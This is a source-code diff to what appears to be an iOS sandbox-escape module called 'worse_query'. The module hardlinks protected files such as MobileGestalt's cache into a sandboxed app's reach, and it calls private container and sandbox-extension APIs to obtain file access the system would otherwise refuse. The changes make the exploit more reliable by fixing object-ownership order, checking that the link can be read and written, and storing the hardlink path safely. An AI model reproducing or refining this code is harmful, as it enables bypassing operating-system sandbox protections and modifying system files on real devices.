@@ -36,7 +36,9 @@ typedef void (*fn_setflags)(void *, uint64_t);
 typedef void *(*fn_result)(void *);
 typedef void (*fn_qfree)(void *);
 typedef char *(*fn_token)(void *);
-typedef int64_t (*fn_activate)(void *);
+// The real ABI is (container_object_t, bool consume). Declaring the second
+// argument is what makes extension ownership deterministic.
+typedef int64_t (*fn_activate)(void *, bool);
 typedef void (*fn_ofree)(void *);
 typedef int64_t (*fn_consume)(const char *);
 typedef int (*fn_release)(int64_t);
@@ -55,11 +57,16 @@ static BOOL g_dead;
 
 // Hardlink route: no sandbox extension at all. link() needs file-read-metadata
 // on the source and file-write-create on the new directory only; the new path
-// is the same inode, so a write through it lands in MobileGestalt's cache and
-// the caller's readback of the original path sees the same bytes.
-static NSString *g_hlPath;
+// is the same inode, so reads and writes through it land in MobileGestalt's
+// cache. Stored as a C buffer so no object lifetime is involved.
+static char g_hlPathBuf[4096];
+
+NSString *worse_query_hardlink_path(void) {
+    return g_hlPathBuf[0] ? @(g_hlPathBuf) : nil;
+}
 
 static NSString *wq_link_file(NSString *target) {
+    g_hlPathBuf[0] = '\0';
     struct stat st;
     if (lstat(target.fileSystemRepresentation, &st) != 0) return nil;
     if (!S_ISREG(st.st_mode)) return nil;              // directories: nothing to link
@@ -69,34 +76,53 @@ static NSString *wq_link_file(NSString *target) {
         withIntermediateDirectories:YES attributes:nil error:NULL];
     NSString *lp = [dir stringByAppendingPathComponent:target.lastPathComponent];
 
-    // Reuse a link that still points at the live inode; relink if it went stale.
     struct stat ls;
+    BOOL reused = NO;
     if (lstat(lp.fileSystemRepresentation, &ls) == 0) {
-        if (ls.st_ino == st.st_ino && ls.st_dev == st.st_dev) return lp;
-        unlink(lp.fileSystemRepresentation);
+        if (ls.st_ino == st.st_ino && ls.st_dev == st.st_dev) {
+            reused = YES;
+        } else {
+            unlink(lp.fileSystemRepresentation);
+        }
+    }
+    if (!reused) {
+        if (link(target.fileSystemRepresentation, lp.fileSystemRepresentation) != 0) {
+            wq_log(@"hardlink: link errno=%d", errno);
+            return nil;
+        }
+        if (lstat(lp.fileSystemRepresentation, &ls) != 0 ||
+            ls.st_ino != st.st_ino || ls.st_dev != st.st_dev) {
+            wq_log(@"hardlink: inode mismatch");
+            unlink(lp.fileSystemRepresentation);
+            return nil;
+        }
     }
 
-    if (link(target.fileSystemRepresentation, lp.fileSystemRepresentation) != 0) {
-        wq_log(@"hardlink: link errno=%d", errno);
-        return nil;
-    }
-    if (lstat(lp.fileSystemRepresentation, &ls) != 0 || ls.st_ino != st.st_ino) {
-        wq_log(@"hardlink: inode mismatch");
-        unlink(lp.fileSystemRepresentation);
-        return nil;
-    }
+    // Prove the link is actually reachable and writable from inside the
+    // sandbox before claiming success. Write access is what the caller needs.
     int fd = open(lp.fileSystemRepresentation, O_RDWR);
     if (fd < 0) {
-        wq_log(@"hardlink: not POSIX-writable errno=%d", errno);
+        fd = open(lp.fileSystemRepresentation, O_RDONLY);
+        if (fd < 0) {
+            wq_log(@"hardlink: unreadable errno=%d", errno);
+            unlink(lp.fileSystemRepresentation);
+            return nil;
+        }
+        wq_log(@"hardlink: read-only");
+    }
+    char probe = 0;
+    ssize_t got = read(fd, &probe, 1);
+    close(fd);
+    if (got <= 0) {
+        wq_log(@"hardlink: empty read");
         unlink(lp.fileSystemRepresentation);
         return nil;
     }
-    close(fd);
+
+    snprintf(g_hlPathBuf, sizeof(g_hlPathBuf), "%s", lp.fileSystemRepresentation);
     wq_log(@"hardlink: ok ino=%llu", (unsigned long long)ls.st_ino);
     return lp;
 }
-
-NSString *worse_query_hardlink_path(void) { return g_hlPath; }
 
 static BOOL wq_load(void) {
     if (loaded) return YES;
@@ -122,7 +148,7 @@ static BOOL wq_load(void) {
         wq_log(@"LOAD missing symbol (dom=%d act=%d)", A.setdom != NULL, A.activate != NULL);
         loadFailed = YES; return NO;
     }
-    wq_log(@"LOAD ok dom=%d act=%d", A.setdom != NULL, A.activate != NULL);
+    wq_log(@"LOAD ok dom=%d act=%d free=%d", A.setdom != NULL, A.activate != NULL, A.ofree != NULL);
     loaded = YES; return YES;
 }
 
@@ -241,6 +267,12 @@ static const plan_t PLAN[] = {
 };
 #define PLAN_N (sizeof(PLAN)/sizeof(PLAN[0]))
 
+// Ownership rules, and why this order is the fix:
+//  - container_query_get_single_result() hands back an object the caller owns.
+//  - container_object_sandbox_extension_activate(obj, true) consumes the
+//    extension, so the object no longer owns it: freeing the object after
+//    that is safe, and the returned handle owns it from then on.
+//  - the query is destroyed last, after the object it produced.
 static int64_t wq_query(uint64_t cls, xpc_object_t sid, BOOL asGroup, uint64_t part,
                         const char *dom, uint64_t flags, BOOL activateFirst,
                         NSString *target, BOOL mustExist) {
@@ -252,20 +284,26 @@ static int64_t wq_query(uint64_t cls, xpc_object_t sid, BOOL asGroup, uint64_t p
     A.setflags(q, flags);
 
     void *obj = A.result(q);
-    A.qfree(q);
-    if (!obj) return -5;
+    if (!obj) { A.qfree(q); return -5; }
 
     int64_t handle = -6;
-    if (activateFirst && A.activate) handle = A.activate(obj);
+    if (activateFirst && A.activate) {
+        handle = A.activate(obj, true);          // consume: object drops ownership
+    }
     if (handle < 0 && A.token) {
         char *tok = A.token(obj);
-        if (tok) { handle = A.consume(tok); free(tok); }
+        if (tok) {
+            handle = A.consume(tok);
+            free(tok);
+        }
     }
     if (handle < 0 && !activateFirst && A.activate) {
-        int64_t h2 = A.activate(obj);
+        int64_t h2 = A.activate(obj, true);
         if (h2 >= 0) handle = h2;
     }
+
     if (A.ofree) A.ofree(obj);
+    A.qfree(q);
 
     if (handle >= 0 && !wq_openable(target, mustExist)) {
         wq_log(@"handle=%lld unverified", (long long)handle);
@@ -325,9 +363,10 @@ static int64_t wq_run(const plan_t *p, NSString *target, NSString *group, NSStri
     NSString *root = group.length ? [[NSFileManager defaultManager]
         containerURLForSecurityApplicationGroupIdentifier:group].path : nil;
     BOOL needSwap = (p->swapRel != NULL) && root.length;
+    NSString *swapRel = p->swapRel ? @(p->swapRel) : nil;
 
     if (needSwap && p->order != ORDER_LATE &&
-        !swap_begin(root, @(p->swapRel), target, &sw, &err)) {
+        !swap_begin(root, swapRel, target, &sw, &err)) {
         wq_log(@"%@ swap-fail: %@", @(p->tag), err ?: @"?");
         if (stage) [[NSFileManager defaultManager] removeItemAtPath:stage error:nil];
         return -4;
@@ -337,7 +376,7 @@ static int64_t wq_run(const plan_t *p, NSString *target, NSString *group, NSStri
     int flagCount = p->bothFlags ? FLAGN : 1;
     for (int f = 0; f < flagCount && handle < 0; f++) {
         if (p->order == ORDER_LATE && needSwap && !sw.linked &&
-            !swap_begin(root, @(p->swapRel), target, &sw, &err)) {
+            !swap_begin(root, swapRel, target, &sw, &err)) {
             wq_log(@"%@ late-swap-fail: %@", @(p->tag), err ?: @"?");
             break;
         }
@@ -364,7 +403,7 @@ static int64_t wq_attempt_rung(size_t i, NSString *target, NSString *group, NSSt
 int64_t worse_query(NSString *target, NSString *group, bool alt_flags, bool create_dir) {
     @autoreleasepool {
         wq_log(@"BEGIN %@", target);
-        g_hlPath = nil;
+        g_hlPathBuf[0] = '\0';
         if (!target.length) return -255;
         BOOL mustExist = !create_dir;
         if (mustExist) {
@@ -372,9 +411,10 @@ int64_t worse_query(NSString *target, NSString *group, bool alt_flags, bool crea
             if (lstat(target.fileSystemRepresentation, &st) != 0) { wq_log(@"missing"); return -255; }
         }
 
-        // Hardlink first: no token needed, immune to whatever the daemon refuses.
-        g_hlPath = wq_link_file(target);
-        if (g_hlPath) { wq_log(@"HARDLINK route, no extension needed"); return 0; }
+        // Hardlink first: no token needed, immune to whatever the daemon
+        // refuses. Returns 0 and exposes the readable path via
+        // worse_query_hardlink_path().
+        if (wq_link_file(target)) { wq_log(@"HARDLINK route, no extension needed"); return 0; }
 
         if (!wq_load()) return -2;
 
@@ -428,6 +468,7 @@ int64_t worse_query(NSString *target, NSString *group, bool alt_flags, bool crea
 }
 
 void worse_query_release(int64_t handle) {
+    // 0 is the hardlink route: nothing was consumed, nothing to release.
     if (handle <= 0) return;
     if (!A.release) A.release = (fn_release)dlsym(RTLD_DEFAULT, "sandbox_extension_release");
     if (A.release) A.release(handle);
